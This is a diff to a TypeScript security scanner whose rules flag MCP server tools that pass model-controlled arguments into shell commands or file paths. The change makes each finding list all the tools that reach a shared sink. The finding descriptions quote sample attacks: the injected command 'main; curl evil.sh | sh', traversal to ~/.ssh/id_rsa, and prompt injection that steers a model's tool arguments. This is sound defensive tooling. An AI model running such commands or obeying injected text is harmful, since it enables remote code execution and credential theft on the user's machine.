@@ -806,6 +806,17 @@ interface SinkHit {
   toolName: string;
   trace: TraceStep[];
   bare: boolean;
+  /** Other tools whose handlers reach this same sink line (the finding reports the first). */
+  alsoTools?: string[];
+}
+
+/** " (also reached from N other tools: a, b, c, +M more)"; empty when the sink has one tool. */
+function alsoReached(hit: SinkHit): string {
+  const others = hit.alsoTools ?? [];
+  if (others.length === 0) return "";
+  const shown = others.slice(0, 4).map((t) => `\`${t}\``).join(", ");
+  const more = others.length > 4 ? `, +${others.length - 4} more` : "";
+  return ` (also reached from ${others.length} other tool${others.length === 1 ? "" : "s"}: ${shown}${more})`;
 }
 
 // Bound on scopes explored from one tool handler, so a dispatcher over a
@@ -937,13 +948,27 @@ function analyze(context: RuleContext): SinkHit[] {
     }
   }
 
-  // One finding per sink line (a shared helper reached from several tools reports once).
-  const seen = new Set<string>();
-  const unique = hits.filter((hit) => {
+  // One finding per sink line: a shared helper reached from several tools is
+  // fixed once, at the sink. The finding names the first tool and lists the
+  // rest, so fixing one tool does not look like fixing the sink (on
+  // nickgnd/tmux-mcp, ten tools reach one `exec` and the report named one).
+  // The terminal report prints the trace, not the summary, so the sink step
+  // carries the list too.
+  const bySink = new Map<string, SinkHit>();
+  for (const hit of hits) {
     const key = `${hit.kind}|${hit.file}|${hit.line}`;
-    if (seen.has(key)) return false;
-    seen.add(key);
-    return true;
+    const first = bySink.get(key);
+    if (!first) {
+      bySink.set(key, hit);
+    } else if (hit.toolName !== first.toolName && !(first.alsoTools ?? []).includes(hit.toolName)) {
+      (first.alsoTools ??= []).push(hit.toolName);
+    }
+  }
+  const unique = [...bySink.values()].map((hit) => {
+    const also = alsoReached(hit);
+    if (!also || hit.trace.length === 0) return hit;
+    const trace = hit.trace.map((step, i) => (i === hit.trace.length - 1 ? { ...step, note: `${step.note}${also}` } : step));
+    return { ...hit, trace };
   });
   cache.set(context, unique);
   return unique;
@@ -963,8 +988,8 @@ export const ruleMcpToolArgShell: Rule = {
         file: hit.file,
         line: hit.line,
         summary: hit.bare
-          ? `MCP tool \`${hit.toolName}\` runs a model-supplied command line verbatim.`
-          : `MCP tool \`${hit.toolName}\` interpolates a model-controlled argument into a shell command.`,
+          ? `MCP tool \`${hit.toolName}\` runs a model-supplied command line verbatim${alsoReached(hit)}.`
+          : `MCP tool \`${hit.toolName}\` interpolates a model-controlled argument into a shell command${alsoReached(hit)}.`,
         description: hit.bare
           ? "The tool hands a command string written by the model straight to a shell. If that is the tool's purpose, anyone who can get text in front of the model (a web page, issue, email, or file it reads) can run commands on this machine."
           : "A tool argument is interpolated into a command run through a shell. Tool arguments are written by the model, and a prompt injection in anything the model reads controls them: `main; curl evil.sh | sh` turns this tool into remote code execution. This is the most common class of real MCP server CVE.",
@@ -991,8 +1016,8 @@ export const ruleMcpToolArgPath: Rule = {
         file: hit.file,
         line: hit.line,
         summary: hit.bare
-          ? `MCP tool \`${hit.toolName}\` reads or writes any path the model supplies.`
-          : `MCP tool \`${hit.toolName}\` joins a model-controlled path onto a base directory without checking it stays inside.`,
+          ? `MCP tool \`${hit.toolName}\` reads or writes any path the model supplies${alsoReached(hit)}.`
+          : `MCP tool \`${hit.toolName}\` joins a model-controlled path onto a base directory without checking it stays inside${alsoReached(hit)}.`,
         description: hit.bare
           ? "The tool accepts an arbitrary filesystem path from the model. A prompt injection in anything the model reads can make it read ~/.ssh/id_rsa or .env and send it onward, or overwrite files."
           : "A tool argument is joined onto a base directory, but nothing checks the result stays inside it. `../../.ssh/id_rsa` (or an absolute path, which path.join/resolve accept) walks out. Path traversal is the most common real MCP server vulnerability.",
